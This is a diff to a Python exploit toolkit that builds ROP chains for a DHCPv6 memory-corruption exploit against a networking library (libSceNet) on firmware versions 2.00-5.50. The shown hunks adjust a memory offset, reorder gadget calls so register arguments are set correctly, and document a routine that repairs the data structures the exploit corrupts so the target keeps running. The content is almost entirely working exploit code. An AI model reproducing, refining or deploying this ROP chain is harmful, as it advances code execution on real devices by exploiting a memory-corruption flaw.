@@ -66,7 +66,7 @@ def set_firmware(fw):
     N_PLT_PTHREAD_CREATE = _sn['plt_pthread_create']
     N_PLT_PTHREAD_JOIN   = _sn['plt_pthread_join']
     N_PLT_MUTEX_UNLOCK   = _sn['plt_pthread_mutex_unlock']
-    N_OFF_CONN_FD    = _sn['buf_recv'] + 0x1000
+    N_OFF_CONN_FD    = 0x85000
     N_OFF_TMR6       = _sn['timer_mgr']
     N_OFF_TMR6_HEAD  = _sn['timer_mgr'] + 8
     N_BUF_RECV       = _sn['buf_recv']
@@ -191,7 +191,8 @@ class Rop:
     def pop_rdi(self, v): self.qw(self._lc(LC_POP_RDI)); self.qw(v)
     def pop_rsi(self, v): self.qw(self._lc(LC_POP_RSI)); self.qw(v)
     def pop_rdx(self, v):
-        """Set RDX. On 5.xx this clobbers RSI — use set_args() instead."""
+        """Set RDX. On 2.00-5.50 the fallback is `pop rsi; mov rdx,rsi; ret`,
+        which clobbers RSI — callers must set RDX before RSI (use set_args())."""
         if LC_POP_RDX is not None:
             self.qw(self._lc(LC_POP_RDX)); self.qw(v)
         elif LC_MOV_RDX_RSI is not None:
@@ -272,12 +273,12 @@ class Rop:
         """Full repair of libSceNet data section after DHCPv6 exploit.
 
         Fixes all corruption from the exploit's exchanges:
-          - timer_mgr_head (N+0x65230): zeroed (stops dangling timer walk)
+          - timer_mgr_head (N+TMR6+8): zeroed (stops dangling timer walk)
           - timer free_head/tail: zeroed
-          - session_list_head (N+0x65218,0x65220): zeroed
+          - session_list_head (N+SH, N+SH+8): zeroed
           - BSS unlink artifacts (N+0x50008,0x50010): zeroed
           - DHCPv6 globals (fds, thread, state): zeroed
-          - data_start (N+0x49160): restored to N+buf_recv
+          - data_start (N+DATA_START): restored to N+buf_recv
           - sceNetSync(3): mutex unlocked, condvar signaled
 
         DHCPv6 fd values are zeroed but not close()'d — this is called by
@@ -333,7 +334,7 @@ class Rop:
     def call5_lk(self, name, a1, a2, a3, a4):
         """Call a 5-arg LK function.  5th arg (R8) is stale — OK for
         sysctlbyname writes (R8 ≥ 4) and aio_multi_wait mode 0 (unused)."""
-        self.pop_rdi(a1); self.pop_rsi(a2); self.pop_rdx(a3); self.pop_rcx(a4)
+        self.pop_rdi(a1); self.pop_rdx(a3); self.pop_rsi(a2); self.pop_rcx(a4)
         self.call_lk(name)
 
     def sysctlbyname_read(self, name_addr, out_addr, lenp_addr):
@@ -396,7 +397,7 @@ class Rop:
 
     def exit_thread(self):
         """Terminate the current thread via thr_exit(NULL).
-        Call repair_net_state() first to release sceNetSync(3)."""
+        Call repair_net_state() first to release shared state."""
         SYS_THR_EXIT = 431
         if (self.pos() // 8) % 2 == 0:
             self.nop()
